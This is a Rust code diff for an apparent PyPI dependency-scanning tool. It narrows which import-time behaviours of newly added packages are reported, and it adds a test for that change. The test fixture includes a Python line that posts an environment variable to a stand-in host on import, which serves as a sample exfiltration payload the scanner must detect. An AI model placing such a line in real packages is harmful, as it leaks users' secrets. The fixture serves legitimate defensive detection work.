@@ -1629,7 +1629,7 @@ pub fn new_pypi_dependency_findings(
     let note = arrival_note(age_days, loaded);
     let label = format!("`{}=={}` ({kind}{note})", dep.id.name, dep.id.version);
     let folder = format!("{}-{}", dep.id.name, dep.id.version);
-    pypi_arrival_findings(dep, age_days, loaded)
+    pypi_arrival_findings(dep, age_days)
         .into_iter()
         .map(|mut f| {
             f.rule = format!("dependency.{}", f.rule);
@@ -1641,15 +1641,15 @@ pub fn new_pypi_dependency_findings(
 }
 
 /// What a PyPI release runs as it arrives, for a project that wasn't installed before (see
-/// [`new_pypi_dependency_findings`] for what counts and how `age_days` caps severity). When
-/// `loaded` (something imports it as it starts), its import-time code counts too, and in any
-/// case call-time code that sends data to a hardcoded host, starts a file it wrote, hides code
-/// or contacts a drop box (see [`runs_once_used`]).
-pub fn pypi_arrival_findings(
-    dep: &PackageAnalysis,
-    age_days: Option<i64>,
-    loaded: bool,
-) -> Vec<Finding> {
+/// [`new_pypi_dependency_findings`] for what counts and how `age_days` caps severity), and
+/// import-time or call-time code that sends data to a hardcoded host, starts a file it wrote,
+/// hides code or contacts a drop box (see [`strong_signal`]).
+///
+/// Other import-time code isn't reported, even when something imports the package as it
+/// starts: on the first-release eval, counting it caught 92.3% of 1,805 malicious packages
+/// instead of 88.2%, but raised 41 of 489 popular projects (8.4%) taken as new, against 7
+/// (1.4%): `eval` in typing-extensions, network setup in urllib3, a process in rich.
+pub fn pypi_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> Vec<Finding> {
     let empty = PackageAnalysis {
         id: PackageId {
             name: dep.id.name.clone(),
@@ -1682,7 +1682,7 @@ pub fn pypi_arrival_findings(
                 || (f.tier == Some(Tier::Install)
                     && runs_on_arrival(f, "pypi.dependency.")
                     && !f.rule.starts_with("pypi.build-dependency."))
-                || (runs_once_used(f, loaded, "pypi.") && !unreached_test(f))
+                || (runs_once_used(f, false, "pypi.") && !unreached_test(f))
         })
         .map(|f| cap_arrival(f, young, dep))
         .collect();
@@ -2473,7 +2473,11 @@ mod tests {
                 "INFO behavior.added.net.host src/cli.rs",
             ]
         );
-        assert!(report.findings[0].message.ends_with("never builds a dependency's binaries)"));
+        assert!(
+            report.findings[0]
+                .message
+                .ends_with("never builds a dependency's binaries)")
+        );
         // The library reaching the same file keeps it as a dependency.
         let mut both = new.clone();
         both.insert(
@@ -2888,6 +2892,35 @@ mod tests {
             &modules
         ));
         assert!(!loads_at_start(&parent("import yamlish\n"), &modules));
+    }
+
+    #[test]
+    fn pypi_arrival_import_time_strong_signals_only() {
+        let wheel = |init: &str| {
+            let mut tree = FileTree::new();
+            tree.insert(
+                "newpkg-0.1.dist-info/METADATA",
+                "Metadata-Version: 2.1\nName: newpkg\nVersion: 0.1\n",
+            );
+            tree.insert("newpkg/__init__.py", init.as_bytes().to_vec());
+            analyze_pypi(&tree).unwrap()
+        };
+        let rules = |dep: &PackageAnalysis| -> Vec<String> {
+            pypi_arrival_findings(dep, Some(2))
+                .iter()
+                .map(|f| format!("{} {}", f.severity, f.rule))
+                .collect()
+        };
+        // Ordinary import-time code (typing-extensions runs `eval` on import) isn't raised,
+        // even for a package published two days ago.
+        assert!(rules(&wheel("import os\nX = eval(os.environ.get('X', '1'))\n")).is_empty());
+        // Data sent to a hardcoded host on import is.
+        assert_eq!(
+            rules(&wheel(
+                "import os, requests\nrequests.post('https://c.example.invalid/k', data=os.environ.get('K'))\n"
+            )),
+            ["HIGH behavior.added.net.send"]
+        );
     }
 
     fn pypi_pkg(version: &str, files: &[(&str, &[u8])]) -> PackageAnalysis {
